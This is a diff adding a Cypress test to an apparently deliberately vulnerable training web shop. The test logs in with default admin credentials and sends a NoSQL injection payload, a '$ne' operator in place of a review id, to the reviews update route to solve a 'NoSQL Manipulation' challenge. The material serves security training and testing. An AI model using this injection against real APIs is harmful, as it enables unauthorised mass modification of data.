@@ -163,4 +163,28 @@ describe('/rest/products/reviews', () => {
       cy.expectChallengeSolved({ challenge: 'Multiple Likes' })
     })
   })
+
+  describe('challenge "noSqlReviewsChallenge"', () => {
+    beforeEach(() => {
+      cy.login({ email: 'admin', password: 'admin123' })
+    })
+
+    it('should be possible to inject a selector into the update route', () => {
+      cy.window().then(async () => {
+        await fetch(`${Cypress.config('baseUrl')}/rest/products/reviews`, {
+          method: 'PATCH',
+          headers: {
+            'Content-type': 'application/json',
+            Authorization: `Bearer ${localStorage.getItem('token')}`
+          },
+          body: JSON.stringify({
+            id: { $ne: -1 },
+            message: 'NoSQL Injection!'
+          })
+        })
+      }).then(() => {
+        cy.expectChallengeSolved({ challenge: 'NoSQL Manipulation' })
+      })
+    })
+  })
 })
